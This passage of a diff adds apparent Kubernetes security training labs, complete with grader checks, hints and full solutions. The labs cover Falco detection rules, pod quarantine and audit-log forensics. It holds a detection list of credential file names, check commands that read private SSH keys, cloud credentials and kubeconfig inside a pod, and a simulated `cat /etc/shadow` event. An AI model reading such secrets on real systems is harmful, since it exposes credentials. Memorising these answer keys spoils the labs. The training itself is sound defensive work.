+            "kind": "NetworkPolicy",
+            "name": "quarantine",
+            "query": "spec.policyTypes[*]",
+            "namespace": "shop",
+            "contains": "Egress"
+          },
+          {
+            "type": "resourceField",
+            "kind": "NetworkPolicy",
+            "name": "quarantine",
+            "query": "spec.ingress",
+            "namespace": "shop",
+            "absent": true
+          },
+          {
+            "type": "resourceField",
+            "kind": "NetworkPolicy",
+            "name": "quarantine",
+            "query": "spec.egress",
+            "namespace": "shop",
+            "absent": true
+          },
+          {
+            "type": "connectivity",
+            "from": {
+              "namespace": "shop",
+              "pod": "client"
+            },
+            "to": "shop/cart-5f7d9",
+            "port": 80,
+            "expect": "deny"
+          },
+          {
+            "type": "connectivity",
+            "from": {
+              "namespace": "shop",
+              "pod": "cart-5f7d9"
+            },
+            "to": "shop/client",
+            "port": 80,
+            "expect": "deny"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "The healthy pod keeps serving",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "cart-8k2mx",
+            "query": "metadata.labels.app",
+            "namespace": "shop",
+            "equals": "cart"
+          },
+          {
+            "type": "connectivity",
+            "from": {
+              "namespace": "shop",
+              "pod": "client"
+            },
+            "to": "shop/cart-8k2mx",
+            "port": 80,
+            "expect": "allow"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`journalctl -u falco | grep -E 'shell|Sensitive'` names the pod.",
+        "cost": 5
+      },
+      {
+        "text": "`kubectl label pod <pod> -n shop app- quarantine=true`: a trailing `-` removes a label.",
+        "cost": 5
+      },
+      {
+        "text": "A policy that selects pods and lists both policy types but no rules denies everything.",
+        "cost": 10
+      }
+    ],
+    "solution": [
+      "journalctl -u falco --no-pager | grep -E 'shell was spawned|Sensitive file'",
+      "kubectl label pod cart-5f7d9 -n shop app- quarantine=true",
+      "cat <<'EOF' > /root/quarantine.yaml\napiVersion: networking.k8s.io/v1\nkind: NetworkPolicy\nmetadata:\n  name: quarantine\n  namespace: shop\nspec:\n  podSelector:\n    matchLabels:\n      quarantine: \"true\"\n  policyTypes: [\"Ingress\", \"Egress\"]\nEOF",
+      "kubectl apply -f /root/quarantine.yaml",
+      "kubectl get pods -n shop --show-labels"
+    ],
+    "explanation": "Removing the selector label takes the pod out of the Service's endpoints immediately (and out of its ReplicaSet, which starts a replacement), so users are no longer served by a compromised pod. The quarantine label plus a deny-all NetworkPolicy then cuts every connection, including the attacker's.\n\nThe pod keeps running for investigation: process list, open connections, memory and the writable layer are all still there. Prepare the quarantine policy in advance in every namespace so the response is a single `kubectl label` command.",
+    "references": [
+      "https://kubernetes.io/docs/concepts/services-networking/network-policies/#default-deny-all-ingress-and-all-egress-traffic",
+      "https://kubernetes.io/docs/concepts/overview/working-with-objects/labels/"
+    ]
+  },
+  {
+    "id": "lab-191",
+    "number": 191,
+    "title": "Detect Credential Theft Inside Containers",
+    "domain": 6,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "falco",
+      "runtime-security",
+      "rules",
+      "credentials"
+    ],
+    "summary": "Write a Falco rule that matches credential files by name, wherever they live.",
+    "scenario": "CI build pods mount SSH deploy keys and cloud credentials in varying locations. Create `/etc/falco/rules.d/credentials.yaml` with a rule `Credential file read in container` (priority `WARNING`) that fires when a process in a container opens for reading:\n\n- a file **named** `id_rsa`, `id_ed25519`, `id_ecdsa`, `credentials`, `.git-credentials` or `.netrc`, in any directory (keep the names in a list `credential_file_names`), or\n- any path ending in `/.kube/config`.\n\nPublic keys (`id_ed25519.pub`) and ordinary files must not match. Output starts with `Credential file read in container` and includes `file=%fd.name` and `k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name`. Load it into the running Falco.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: ci\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: builder\n  namespace: ci\n  labels:\n    app: builder\nspec:\n  containers:\n  - name: app\n    image: python:3.12-slim\n    command: [\"sleep\", \"infinity\"]\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The rule is loaded",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "falco --validate /etc/falco/rules.d/credentials.yaml >/dev/null 2>&1; echo $?",
+            "matches": "^0$"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/falco/rules.d/credentials.yaml",
+            "query": "[0].list",
+            "equals": "credential_file_names"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Credential reads alert",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec builder -n ci -- cat /root/.ssh/id_ed25519 >/dev/null 2>&1; kubectl exec builder -n ci -- cat /home/app/.aws/credentials >/dev/null 2>&1; kubectl exec builder -n ci -- cat /home/app/.kube/config >/dev/null 2>&1; kubectl exec builder -n ci -- cat /root/.ssh/id_ed25519.pub >/dev/null 2>&1; kubectl exec builder -n ci -- cat /etc/os-release >/dev/null 2>&1; journalctl -u falco --no-pager | grep 'Warning Credential file read in container' | grep -oE 'file=\\S+' | sort -u | tr '\\n' ' '",
+            "matches": "^file=/home/app/\\.aws/credentials file=/home/app/\\.kube/config file=/root/\\.ssh/id_ed25519 $"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`fd.filename` is the base name of `fd.name`: `fd.filename in (credential_file_names)` matches the file in any directory.",
+        "cost": 10
+      },
+      {
+        "text": "`fd.name glob '*/.kube/config'` matches any path ending in `/.kube/config`.",
+        "cost": 5
+      },
+      {
+        "text": "Remember `open_read and container`, then restart Falco.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "cat <<'EOF' > /etc/falco/rules.d/credentials.yaml\n- list: credential_file_names\n  items: [id_rsa, id_ed25519, id_ecdsa, credentials, .git-credentials, .netrc]\n\n- rule: Credential file read in container\n  desc: A private SSH key or a cloud/git credential file was opened for reading inside a container.\n  condition: open_read and container and (fd.filename in (credential_file_names) or fd.name glob '*/.kube/config')\n  output: Credential file read in container (file=%fd.name process=%proc.name command=%proc.cmdline k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name)\n  priority: WARNING\n  tags: [container, credentials, mitre_credential_access, T1552]\nEOF",
+      "falco --validate /etc/falco/rules.d/credentials.yaml",
+      "systemctl restart falco",
+      "kubectl exec builder -n ci -- cat /root/.ssh/id_ed25519",
+      "journalctl -u falco --no-pager | grep 'Credential file'"
+    ],
+    "explanation": "Credentials are what attackers look for first after landing in a container: SSH keys to pivot, cloud credentials to escalate outside the cluster, kubeconfigs to talk to the API. Matching on file *names* rather than full paths catches them wherever a build image or volume puts them.\n\nFalco gives you several string operators: `=`, `in` and `pmatch` for exact values and prefixes, `startswith`, `endswith`, `contains` and `glob` for patterns. Prefer the most specific one that works, since broad patterns turn into noise.",
+    "references": [
+      "https://falco.org/docs/concepts/rules/conditions/#operators",
+      "https://attack.mitre.org/techniques/T1552/001/"
+    ]
+  },
+  {
+    "id": "lab-192",
+    "number": 192,
+    "title": "Allow-List the Processes of an Image",
+    "domain": 6,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "falco",
+      "runtime-security",
+      "rules",
+      "allowlist"
+    ],
+    "summary": "Invert detection: instead of listing bad processes, alert on anything an image is not expected to run.",
+    "scenario": "Deny-lists miss renamed tools. For the `nginx` image, the team wants an **allow-list**: only `nginx` itself may start.\n\nCreate `/etc/falco/rules.d/nginx-allowlist.yaml` with a list `nginx_allowed_processes` (containing `nginx`) and a rule `Unexpected process in nginx container` (priority `NOTICE`) that fires when any **other** process starts in a container whose image repository is `nginx` or `docker.io/library/nginx`. Output starts with `Unexpected process in nginx container` and includes `process=%proc.name` and `k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name`.\n\nContainers from other images must not be affected. Load the rule.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: web\n  namespace: shop\n  labels:\n    app: web\nspec:\n  containers:\n  - name: app\n    image: nginx:1.27\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: cache\n  namespace: shop\n  labels:\n    app: cache\nspec:\n  containers:\n  - name: app\n    image: redis:7.4-alpine\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The rule is loaded",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "falco --validate /etc/falco/rules.d/nginx-allowlist.yaml >/dev/null 2>&1; echo $?",
+            "matches": "^0$"
+          },
+          {
+            "type": "yamlPath",
+            "path": "/etc/falco/rules.d/nginx-allowlist.yaml",
+            "query": "[0].items[0]",
+            "equals": "nginx"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Only unexpected processes in nginx alert",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec web -n shop -- nginx -t >/dev/null 2>&1; kubectl exec web -n shop -- ls / >/dev/null 2>&1; kubectl exec cache -n shop -- redis-cli ping >/dev/null 2>&1; kubectl exec cache -n shop -- ls / >/dev/null 2>&1; journalctl -u falco --no-pager | grep 'Notice Unexpected process in nginx container' | grep -oE 'process=\\S+ .*k8s_pod=\\S+' | sed -E 's/ command=.*k8s_pod=/ /' | sort -u | tr '\\n' ' '",
+            "matches": "^process=ls web\\)? $"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`container.image.repository in (nginx, docker.io/library/nginx)` selects the image; `not proc.name in (nginx_allowed_processes)` inverts the list.",
+        "cost": 10
+      },
+      {
+        "text": "Test with `kubectl exec web -n shop -- ls /` (alerts) and `kubectl exec web -n shop -- nginx -t` (does not).",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "cat <<'EOF' > /etc/falco/rules.d/nginx-allowlist.yaml\n- list: nginx_allowed_processes\n  items: [nginx]\n\n- rule: Unexpected process in nginx container\n  desc: Only nginx itself should run in nginx containers; anything else is a deviation from the image's purpose.\n  condition: spawned_process and container and container.image.repository in (nginx, docker.io/library/nginx) and not proc.name in (nginx_allowed_processes)\n  output: Unexpected process in nginx container (process=%proc.name command=%proc.cmdline parent=%proc.pname image=%container.image.repository k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name)\n  priority: NOTICE\n  tags: [container, allowlist]\nEOF",
+      "falco --validate /etc/falco/rules.d/nginx-allowlist.yaml",
+      "systemctl restart falco",
+      "kubectl exec web -n shop -- ls /",
+      "journalctl -u falco --no-pager | grep 'Unexpected process'"
+    ],
+    "explanation": "An allow-list describes what *should* happen, so anything new, including tools you have never heard of, stands out. It works best for single-purpose images (nginx, a Go binary, a distroless app) where the expected process set is tiny and stable.\n\nKeep allow-list rules at a modest priority while you learn the workload's real behaviour (health checks, reloads, entrypoint scripts) and add those to the list before escalating. Distroless images make the list nearly enforceable: there is simply nothing else to run.",
+    "references": [
+      "https://falco.org/docs/concepts/rules/basic-elements/#lists",
+      "https://kubernetes.io/blog/2023/09/12/local-k8s-development-tools/"
+    ]
+  },
+  {
+    "id": "lab-193",
+    "number": 193,
+    "title": "Correlate Falco Alerts with the Audit Log",
+    "domain": 6,
+    "difficulty": "hard",
+    "xp": 350,
+    "timeLimitMinutes": 25,
+    "tags": [
+      "audit-analysis",
+      "falco",
+      "forensics",
+      "rbac"
+    ],
+    "summary": "Join what happened inside a container (Falco) with who opened the session (audit log).",
+    "scenario": "Falco reported that `/etc/shadow` was read through an interactive shell in one of the pods in `shop`. Two engineers had exec access that morning. Falco knows *what* happened; the audit log (`/var/log/kubernetes/audit/audit.log`) knows *who* opened each session.\n\n1. Find the pod and time from Falco's output, then the user whose exec session into that pod started just before. Write the username to `/root/incident/user.txt`.\n2. Revoke that user's exec access in `shop` by deleting their RoleBinding. The other engineer keeps theirs.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: web\n  namespace: shop\n  labels:\n    app: web\nspec:\n  containers:\n  - name: app\n    image: nginx:1.27\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: api\n  namespace: shop\n  labels:\n    app: api\nspec:\n  containers:\n  - name: app\n    image: python:3.12-slim\n    command: [\"sleep\", \"infinity\"]\n",
+        "apiVersion: rbac.authorization.k8s.io/v1\nkind: Role\nmetadata:\n  name: pod-debugger\n  namespace: shop\nrules:\n- apiGroups: [\"\"]\n  resources: [\"pods\", \"pods/log\"]\n  verbs: [\"get\", \"list\"]\n- apiGroups: [\"\"]\n  resources: [\"pods/exec\"]\n  verbs: [\"create\"]\n",
+        "apiVersion: rbac.authorization.k8s.io/v1\nkind: RoleBinding\nmetadata:\n  name: ravi-debug\n  namespace: shop\nroleRef:\n  apiGroup: rbac.authorization.k8s.io\n  kind: Role\n  name: pod-debugger\nsubjects:\n- kind: User\n  apiGroup: rbac.authorization.k8s.io\n  name: ravi\n",
+        "apiVersion: rbac.authorization.k8s.io/v1\nkind: RoleBinding\nmetadata:\n  name: mia-debug\n  namespace: shop\nroleRef:\n  apiGroup: rbac.authorization.k8s.io\n  kind: Role\n  name: pod-debugger\nsubjects:\n- kind: User\n  apiGroup: rbac.authorization.k8s.io\n  name: mia\n"
+      ],
+      "files": [
+        {
+          "path": "/var/log/kubernetes/audit/audit.log",
+          "content": "{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0001-3c1b-4d2e-8f90-1a2b3c4d0001\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/pods\",\"verb\":\"get\",\"user\":{\"username\":\"mia\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"10.0.4.44\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"shop\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-15T10:00:51.120000Z\",\"stageTimestamp\":\"2026-01-15T10:00:51.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0002-3c1b-4d2e-8f90-1a2b3c4d0002\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/pods/web/exec?command=sh&container=billing&stdin=true&stdout=true&tty=true\",\"verb\":\"create\",\"user\":{\"username\":\"ravi\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"10.0.4.62\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"shop\",\"apiVersion\":\"v1\",\"name\":\"web\",\"subresource\":\"exec\"},\"responseStatus\":{\"metadata\":{},\"code\":101},\"requestReceivedTimestamp\":\"2026-01-15T10:02:11.120000Z\",\"stageTimestamp\":\"2026-01-15T10:02:11.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0003-3c1b-4d2e-8f90-1a2b3c4d0003\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/pods/api/exec?command=sh&container=billing&stdin=true&stdout=true&tty=true\",\"verb\":\"create\",\"user\":{\"username\":\"mia\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"10.0.4.44\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"shop\",\"apiVersion\":\"v1\",\"name\":\"api\",\"subresource\":\"exec\"},\"responseStatus\":{\"metadata\":{},\"code\":101},\"requestReceivedTimestamp\":\"2026-01-15T10:05:00.120000Z\",\"stageTimestamp\":\"2026-01-15T10:05:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0004-3c1b-4d2e-8f90-1a2b3c4d0004\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/pods/api/exec?command=sh&container=billing&stdin=true&stdout=true&tty=true\",\"verb\":\"create\",\"user\":{\"username\":\"ravi\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"10.0.4.62\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"shop\",\"apiVersion\":\"v1\",\"name\":\"api\",\"subresource\":\"exec\"},\"responseStatus\":{\"metadata\":{},\"code\":101},\"requestReceivedTimestamp\":\"2026-01-15T10:09:40.120000Z\",\"stageTimestamp\":\"2026-01-15T10:09:40.141000Z\"}\n",
+          "mode": "600"
+        },
+        {
+          "path": "/root/incident/",
+          "content": ""
+        }
+      ],
+      "falcoEvents": [
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "d8419629ff8d",
+          "container.name": "app",
+          "container.image.repository": "nginx",
+          "container.image.tag": "1.27",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "web",
+          "evt.time": "10:02:13.118204771",
+          "evt.datetime": "2026-01-15T10:02:13.118204771Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "bash",
+          "proc.exepath": "/bin/bash",
+          "proc.cmdline": "bash",
+          "proc.pname": "runc",
+          "proc.tty": 34816
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "d8419629ff8d",
+          "container.name": "app",
+          "container.image.repository": "nginx",
+          "container.image.tag": "1.27",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "web",
+          "evt.time": "10:02:20.774019231",
+          "evt.datetime": "2026-01-15T10:02:20.774019231Z",
+          "evt.type": "openat",
+          "evt.dir": "<",
+          "evt.is_open_read": true,
+          "evt.is_open_write": false,
+          "fd.typechar": "f",
+          "fd.num": 3,
+          "fd.name": "/etc/shadow",
+          "proc.name": "cat",
+          "proc.exepath": "/usr/bin/cat",
+          "proc.cmdline": "cat /etc/shadow",
+          "proc.pname": "runc",
+          "proc.tty": 34816
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "fb98f3627dfc",
+          "container.name": "app",
+          "container.image.repository": "python",
+          "container.image.tag": "3.12-slim",
+          "k8s.ns.name": "shop",
+          "k8s.pod.name": "api",
+          "evt.time": "10:05:02.330194021",
+          "evt.datetime": "2026-01-15T10:05:02.330194021Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "bash",
+          "proc.exepath": "/bin/bash",
+          "proc.cmdline": "bash",
+          "proc.pname": "runc",
+          "proc.tty": 34816
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The user is identified",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/incident/user.txt",
+            "matches": "^\\s*ravi\\s*$"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Only that user loses exec access",
+        "checks": [
+          {
+            "type": "resourceExists",
+            "kind": "RoleBinding",
+            "name": "ravi-debug",
+            "namespace": "shop",
+            "negate": true
+          },
+          {
+            "type": "rbacCan",
+            "as": "ravi",
+            "verb": "create",
+            "resource": "pods/exec",
+            "expect": false,
+            "namespace": "shop"
+          },
+          {
+            "type": "rbacCan",
+            "as": "mia",
+            "verb": "create",
+            "resource": "pods/exec",
+            "expect": true,
+            "namespace": "shop"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`journalctl -u falco | grep 'Sensitive file'` gives the pod and the time (`10:02:20`).",
+        "cost": 5
+      },
+      {
+        "text": "`jq -r 'select(.objectRef.subresource == \"exec\") | [.requestReceivedTimestamp, .user.username, .objectRef.name] | @tsv' audit.log`",
+        "cost": 10
+      },
+      {
+        "text": "Both users exec'd into `api` too, so match on the pod *and* the time.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "journalctl -u falco --no-pager | grep -E 'shell was spawned|Sensitive file'",
+      "jq -r 'select(.objectRef.subresource == \"exec\") | [.requestReceivedTimestamp, .user.username, .objectRef.name] | @tsv' /var/log/kubernetes/audit/audit.log",
+      "echo ravi > /root/incident/user.txt",
+      "kubectl delete rolebinding ravi-debug -n shop"
+    ],
+    "explanation": "Falco sees system calls inside the container but not Kubernetes identities: an exec session shows up as a shell whose parent is `runc`, with user `root`. The API server's audit log records the authenticated user who opened the session. Correlating the two by pod and timestamp is the standard way to attribute actions inside containers.\n\nMake the join easy in advance: synchronised clocks, `RequestResponse` audit level for `pods/exec` (it records the command), and Falco's `k8s.pod.name` and `container.id` fields in every alert.",
+    "references": [
+      "https://kubernetes.io/docs/tasks/debug/debug-cluster/audit/",
+      "https://falco.org/docs/concepts/outputs/formatting/"
+    ]
+  },
+  {
+    "id": "lab-194",
+    "number": 194,
+    "title": "Restore a Deleted NetworkPolicy and Find the Culprit",
+    "domain": 6,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "audit-analysis",
+      "forensics",
+      "rbac",
+      "networkpolicy"
+    ],
+    "summary": "Identify which identity removed a security control, restore it and take the permission away.",
+    "scenario": "The `default-deny` NetworkPolicy in namespace `prod` disappeared overnight. A copy is in `/root/backup/default-deny.yaml`. The audit log is `/var/log/kubernetes/audit/audit.log`.\n\n1. Write the username that deleted the policy to `/root/incident/user.txt`.\n2. Restore the policy.\n3. That identity is a deployment pipeline. Edit its ClusterRole `pipeline` so it can still read NetworkPolicies (`get`, `list`, `watch`) but no longer change or delete them. Its Deployment permissions stay as they are.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: ci\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: prod\n",
+        "apiVersion: v1\nkind: ServiceAccount\nmetadata:\n  name: pipeline\n  namespace: ci\n",
+        "apiVersion: rbac.authorization.k8s.io/v1\nkind: ClusterRole\nmetadata:\n  name: pipeline\nrules:\n- apiGroups: [\"apps\"]\n  resources: [\"deployments\"]\n  verbs: [\"get\", \"list\", \"patch\", \"update\"]\n- apiGroups: [\"networking.k8s.io\"]\n  resources: [\"networkpolicies\"]\n  verbs: [\"*\"]\n",
+        "apiVersion: rbac.authorization.k8s.io/v1\nkind: ClusterRoleBinding\nmetadata:\n  name: pipeline\nroleRef:\n  apiGroup: rbac.authorization.k8s.io\n  kind: ClusterRole\n  name: pipeline\nsubjects:\n- kind: ServiceAccount\n  name: pipeline\n  namespace: ci\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: web\n  namespace: prod\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: web\n  template:\n    metadata:\n      labels:\n        app: web\n    spec:\n      containers:\n      - name: web\n        image: nginx:1.27\n"
+      ],
+      "files": [
+        {
+          "path": "/var/log/kubernetes/audit/audit.log",
+          "content": "{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0001-3c1b-4d2e-8f90-1a2b3c4d0001\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/apis/apps/v1/namespaces/prod/deployments/web\",\"verb\":\"get\",\"user\":{\"username\":\"system:serviceaccount:ci:pipeline\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:ci\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.57\"],\"userAgent\":\"helm/3.16.2\",\"objectRef\":{\"resource\":\"deployments\",\"namespace\":\"prod\",\"apiVersion\":\"v1\",\"name\":\"web\",\"apiGroup\":\"apps\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T01:00:02.120000Z\",\"stageTimestamp\":\"2026-01-14T01:00:02.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0002-3c1b-4d2e-8f90-1a2b3c4d0002\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/apis/apps/v1/namespaces/prod/deployments/web\",\"verb\":\"patch\",\"user\":{\"username\":\"system:serviceaccount:ci:pipeline\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:ci\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.57\"],\"userAgent\":\"helm/3.16.2\",\"objectRef\":{\"resource\":\"deployments\",\"namespace\":\"prod\",\"apiVersion\":\"v1\",\"name\":\"web\",\"apiGroup\":\"apps\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T01:00:03.120000Z\",\"stageTimestamp\":\"2026-01-14T01:00:03.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0003-3c1b-4d2e-8f90-1a2b3c4d0003\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/prod/networkpolicies/default-deny\",\"verb\":\"get\",\"user\":{\"username\":\"lena\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"10.0.4.31\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"networkpolicies\",\"namespace\":\"prod\",\"apiVersion\":\"v1\",\"name\":\"default-deny\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T01:20:44.120000Z\",\"stageTimestamp\":\"2026-01-14T01:20:44.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0004-3c1b-4d2e-8f90-1a2b3c4d0004\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/apis/networking.k8s.io/v1/namespaces/prod/networkpolicies/default-deny\",\"verb\":\"delete\",\"user\":{\"username\":\"system:serviceaccount:ci:pipeline\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:ci\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.57\"],\"userAgent\":\"helm/3.16.2\",\"objectRef\":{\"resource\":\"networkpolicies\",\"namespace\":\"prod\",\"apiVersion\":\"v1\",\"name\":\"default-deny\",\"apiGroup\":\"networking.k8s.io\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T01:31:09.120000Z\",\"stageTimestamp\":\"2026-01-14T01:31:09.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0005-3c1b-4d2e-8f90-1a2b3c4d0005\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/prod/networkpolicies\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:kube-system:generic-garbage-collector\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"172.30.1.2\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"networkpolicies\",\"namespace\":\"prod\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T01:31:10.120000Z\",\"stageTimestamp\":\"2026-01-14T01:31:10.141000Z\"}\n",
+          "mode": "600"
+        },
+        {
+          "path": "/root/backup/default-deny.yaml",
+          "content": "apiVersion: networking.k8s.io/v1\nkind: NetworkPolicy\nmetadata:\n  name: default-deny\n  namespace: prod\nspec:\n  podSelector: {}\n  policyTypes: [\"Ingress\"]\n"
+        },
+        {
+          "path": "/root/incident/",
+          "content": ""
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The culprit is identified",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/incident/user.txt",
+            "matches": "^\\s*system:serviceaccount:ci:pipeline\\s*$"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The policy is back",
+        "checks": [
+          {
+            "type": "resourceExists",
+            "kind": "NetworkPolicy",
+            "name": "default-deny",
+            "namespace": "prod"
+          },
+          {
+            "type": "resourceField",
+            "kind": "NetworkPolicy",
+            "name": "default-deny",
+            "query": "spec.policyTypes[*]",
+            "namespace": "prod",
+            "contains": "Ingress"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "The pipeline can only read NetworkPolicies",
+        "checks": [
+          {
+            "type": "rbacCan",
+            "as": "system:serviceaccount:ci:pipeline",
+            "verb": "delete",
+            "resource": "networkpolicies.networking.k8s.io",
+            "expect": false,
+            "namespace": "prod"
+          },
+          {
+            "type": "rbacCan",
+            "as": "system:serviceaccount:ci:pipeline",
+            "verb": "create",
+            "resource": "networkpolicies.networking.k8s.io",
+            "expect": false,
+            "namespace": "prod"
+          },
+          {
+            "type": "rbacCan",
+            "as": "system:serviceaccount:ci:pipeline",
+            "verb": "list",
+            "resource": "networkpolicies.networking.k8s.io",
+            "expect": true,
+            "namespace": "prod"
+          },
+          {
+            "type": "rbacCan",
+            "as": "system:serviceaccount:ci:pipeline",
+            "verb": "patch",
+            "resource": "deployments.apps",
+            "expect": true,
+            "namespace": "prod"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`jq -c 'select(.verb == \"delete\") | [.user.username, .objectRef.resource, .objectRef.name]' audit.log`",
+        "cost": 5
+      },
+      {
+        "text": "`kubectl apply -f /root/backup/default-deny.yaml`",
+        "cost": 5
+      },
+      {
